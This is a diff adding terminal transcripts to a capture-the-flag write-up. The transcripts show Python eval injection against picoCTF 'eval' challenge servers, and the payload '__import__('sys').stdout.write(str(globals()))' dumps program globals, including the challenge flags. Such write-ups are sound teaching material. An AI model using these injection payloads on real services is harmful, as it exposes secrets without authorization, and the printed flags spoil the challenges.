@@ -67,6 +67,16 @@ Enter number 2> (x - 7) * 6 / (-5)
 Here ya go!  eval_is_best_thing_evar
 ```
 
+```
+$ nc python.picoctf.com 6361
+Welcome to mystery math!
+Enter number 1> __import__('sys').stdout.write(str(globals()))
+{'__builtins__': <module '__builtin__' (built-in)>, '__file__': '/home/py1/task1.py', '__package__': None, 'flag': 'eval_is_best_thing_evar', '__name__': '__main__', '__doc__': None}Traceback (most recent call last):
+  File "/home/py1/task1.py", line 9, in <module>
+    x = x*x + ord(flag[0]) * ord(flag[1]) + ord(flag[2]) * x
+TypeError: unsupported operand type(s) for *: 'NoneType' and 'NoneType'
+```
+
 ## eval2
 
 TODO
@@ -94,6 +104,20 @@ guess> flag[20:25]
  --------------------- 
 guess> flag[21:26]
 You must guess a 5-digit code!
+```
+
+```
+$ nc python.picoctf.com 6362
+Master Mind Game
+I've set my code. Guess it!
+Rules: You should input your guesses as 5 digits separated by commas.
+       I will respond by marking the correct digits with a 2, marking
+       digits in the wrong place with a 1, and marking wrong digits 0.
+guess> __import__('sys').stdout.write(str(globals()))
+{'randint': <bound method Random.randint of <random.Random object at 0x23e9400>>, '__builtins__': <module '__builtin__' (built-in)>, '__file__': '/home/py2/task2.py', '__package__': None, 'flag': 'i_are_a_pyeval_mastermind', 'mm_code': (5, 1, 5, 7, 8), '__name__': '__main__', '__doc__': None, 'printpegs': <function printpegs at 0x7fe7231d8c08>}Traceback (most recent call last):
+  File "/home/py2/task2.py", line 26, in <module>
+    if len(guess) != 5:
+TypeError: object of type 'NoneType' has no len()
 ```
 
 ## eval3
